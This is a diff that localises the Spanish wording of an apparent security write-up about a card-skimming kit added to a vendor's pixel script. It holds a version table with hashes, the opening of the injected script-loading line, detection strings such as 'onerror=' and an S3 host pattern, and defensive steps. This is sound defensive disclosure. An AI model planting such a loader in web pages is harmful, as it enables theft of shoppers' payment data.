@@ -71,11 +71,11 @@ urlscan conserva los bytes de cada script que registra, por lo que pudimos fecha
 
 | Versión | Tamaño | SHA-256 (prefijo) | Observado |
 |---|---|---|---|
-| Limpia | 3808 B | `e524521ead7a` | hasta el 22 nov 11:17 UTC |
-| **Modificada** (una línea añadida al final) | 4010 B | `ac234b0b1b6c` | **23 nov 04:47 – 24 nov 16:51 UTC** |
-| Limpia | 3809 B | `5a65040df44d` | desde el 24 nov 23:01 UTC |
+| Limpia | 3,808 B | `e524521ead7a` | hasta el 22 nov 11:17 UTC |
+| **Modificada** (una línea agregada al final) | 4,010 B | `ac234b0b1b6c` | **23 nov 04:47 – 24 nov 16:51 UTC** |
+| Limpia | 3,809 B | `5a65040df44d` | desde el 24 nov 23:01 UTC |
 
-La línea añadida:
+La línea agregada:
 
 ```js
 ;(function(){try{var s=document.createElement("script");
@@ -130,7 +130,7 @@ SHA-256   ac234b0b1b6ceb6da6270b228685af4ec16a98d118a972b15402ca9e6fb99213  (mod
 
 1. **Busque en el HTML renderizado, no solo en el código fuente.** Busque en el HTML `onerror=` y `-static.s3.amazonaws.com`, incluido el texto que procede de un CMS, de archivos de traducción, de un gestor de etiquetas, de la configuración del banner de consentimiento y de las API de configuración de sus proveedores.
 2. **Revise los intervalos de cambios de sus proveedores.** Si usa el píxel de Quorum, considere el periodo del 22 al 24 de noviembre como un intervalo de exposición y revíselo con su proveedor de pagos.
-3. **Defina una lista de permitidos en `connect-src` en las páginas de pago.** Bloquea el arranque de este kit. Añada `script-src` sin `'unsafe-inline'` para impedir los manejadores `onerror` en línea.
+3. **Defina una lista de permitidos en `connect-src` en las páginas de pago.** Bloquea el arranque de este kit. Agregue `script-src` sin `'unsafe-inline'` para impedir los manejadores `onerror` en línea.
 4. **Averigüe quién escribió el campo y, después, rote las credenciales.** Consulte el registro de auditoría o el historial del almacén de contenido para identificar la cuenta o el proceso que modificó por última vez el texto afectado. Rote las credenciales y active la MFA en todas las cuentas que puedan editar contenido de página, etiquetas o la configuración de etiquetas, no solo en las credenciales de despliegue de código. Si ninguna cuenta explica el cambio, busque un fallo de la aplicación en el componente que almacena ese contenido.
 5. **Pruebe del mismo modo en que apunta el atacante.** Use un navegador con tamaño de teléfono y pantalla táctil en el paso de pago real. Los escaneos de escritorio de la página de inicio no detectan este kit.
 
